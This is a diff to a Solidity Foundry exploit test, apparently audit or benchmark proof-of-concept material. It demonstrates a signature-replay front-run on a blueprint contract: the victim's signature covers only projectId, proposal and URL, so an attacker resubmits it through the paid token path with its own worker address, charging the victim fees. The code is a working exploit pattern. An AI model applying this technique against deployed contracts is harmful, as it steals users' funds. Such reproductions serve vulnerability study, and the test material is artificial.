@@ -9,6 +9,8 @@ contract Exploit_225_L00_r1 is ExhibitHarness {
     function _setup() private {
         nft = new MockERC721();
         blueprint.setNFTContractAddress(address(nft));
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
     }
 
     function exploit() internal override {
@@ -18,39 +20,43 @@ contract Exploit_225_L00_r1 is ExhibitHarness {
 
         _setup();
 
-        address victim = vm.addr(0xA11CE);
+        uint256 pk = 0xA11CE;
+        address victim = vm.addr(pk);
         address attacker = makeAddr("attacker");
         address attackerWorker = makeAddr("attackerWorker");
+        address feeWallet = 0x7D8be0Dd8915E3511fFDDABDD631812be824f578;
 
-        // victim owns NFT tokenId 1
+        // victim normal setup: funds, approval for protocol payments, owns NFT tokenId 1
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
         nft.mint(victim, 1);
 
-        // victim signs intent for createAgentWithSigWithNFT (digest covers only
-        // projectId, base64RecParam, serverURL - NOT privateWorkerAddress/tokenId)
-        string memory proposal = "proposal";
-        string memory serverURL = "https://app.crestal.network";
-        bytes32 pid = bytes32(uint256(0x1234));
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, serverURL);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
+
+        // victim signs digest only covering (projectId, base64Proposal, serverURL),
+        // intending the FREE NFT path createAgentWithSigWithNFT
+        string memory proposal = "prop";
+        string memory url = "https://app.crestal.network";
+        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, proposal, url);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
         bytes memory sig = abi.encodePacked(r, s, v);
 
-        // attacker observing the mempool front-runs with substituted privateWorkerAddress
+        // attacker front-runs: replays signature via the PAID token path with
+        // substituted tokenAddress and its own privateWorkerAddress
         vm.prank(attacker);
-        bytes32 requestID = blueprint.createAgentWithSigWithNFT(
-            pid, proposal, attackerWorker, serverURL, sig, 1
+        bytes32 reqId = blueprint.createAgentWithTokenWithSig(
+            projectId, proposal, attackerWorker, url, address(mockToken), sig
         );
 
-        // harmful outcome: victim's agent is bound to attacker-chosen worker
-        (BlueprintCore.Status st, address w) = blueprint.requestDeploymentStatus(requestID);
-        assertTrue(w == attackerWorker, "worker not hijacked");
-        assertTrue(st == BlueprintCore.Status.Pickup, "not picked");
-
-        // victim's own intended transaction now reverts (projectId exists)
-        vm.prank(victim);
-        try blueprint.createAgentWithSigWithNFT(pid, proposal, victim, serverURL, sig, 1) {
-            fail("victim call should revert");
-        } catch {
-            // expected: DoS
-        }
+        // harmful outcome: victim charged 100e18 despite intending free NFT creation,
+        // and deployment assigned to attacker's worker
+        assertEq(mockToken.balanceOf(victim), 900e18, "victim not charged");
+        assertEq(mockToken.balanceOf(feeWallet), 100e18, "fees not taken");
+        (, address w) = blueprint.requestDeploymentStatus(reqId);
+        assertEq(w, attackerWorker, "not attacker worker");
     }
 }
